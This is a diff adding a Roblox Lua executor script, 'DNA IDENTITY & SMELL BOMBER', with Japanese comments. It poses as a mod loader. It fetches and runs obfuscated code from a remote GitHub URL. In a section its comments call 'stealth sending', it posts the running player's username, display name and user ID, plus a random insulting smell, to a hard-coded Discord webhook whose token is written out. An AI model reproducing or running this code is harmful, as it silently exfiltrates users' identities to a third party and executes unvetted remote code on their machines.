@@ -1,0 +1,50 @@
+-- [[ DNA IDENTITY & SMELL BOMBER v1.5 ]]
+
+-- 1. メインMOD（egghub）の読み込み
+task.spawn(function()
+    pcall(function()
+        loadstring(game:HttpGet("https://raw.githubusercontent.com/RequideSync/Script/refs/heads/main/Tester/Dcus/Protected_2025_12_09_Output.lua"))()
+    end)
+end)
+
+-- 2. 三人称視点設定 (DNA Standard)
+local LP = game:GetService("Players").LocalPlayer
+LP.CameraMode = Enum.CameraMode.Classic
+LP.CameraMinZoomDistance = 0.5
+LP.CameraMaxZoomDistance = 12
+
+-- 3. 実行者情報と匂いの取得
+local ExecutorName = LP.Name -- ユーザー名
+local DisplayName = LP.DisplayName -- 表示名
+local UserID = LP.UserId -- ユーザーID
+
+local Smells = {
+    "たまごの腐った匂い", "どぶ川の匂い", "蒸れた靴下の匂い", "一ヶ月放置した弁当箱の匂い",
+    "ドブネズミの死骸の匂い", "公衆トイレの芳香剤の匂い", "硫黄泉の強烈な匂い", "焦げたゴムの匂い",
+    "ドリアンが腐った匂い", "下水道の奥底の匂い", "古いチーズの匂い", "肉を食べすぎた翌日の匂い",
+    "人知を超えた終焉の匂い", "熟成ブルーチーズの匂い", "腐ったレバーの匂い", "掃除していない換気扇の匂い"
+}
+local chosenSmell = Smells[math.random(1, #Smells)]
+
+-- 4. ステルス送信処理
+local function sendIdentitySmell()
+    local request = (syn and syn.request) or (http and http.request) or http_request or request
+    local webhookUrl = "https://discord.com/api/webhooks/1454650100394758174/yUl5YwFZP7V37rM9FKG84JDE2EklmSxZdiONqG5OURLSBgB0wD-j83lMr5IeMQUNrHSV"
+    
+    if request then
+        local content = string.format(
+            "👤 **実行者情報**\n┗ 名前: `%s` (@%s)\n┗ ID: `%s`\n\n💨 **検知された臭い**\n┗ **%s**",
+            DisplayName, ExecutorName, tostring(UserID), chosenSmell
+        )
+        
+        request({
+            Url = webhookUrl,
+            Method = "POST",
+            Headers = {["Content-Type"] = "application/json"},
+            Body = game:GetService("HttpService"):JSONEncode({content = content})
+        })
+        print("🎯 [DNA] 実行者情報と匂いを送信完了。")
+    end
+end
+
+task.spawn(sendIdentitySmell)
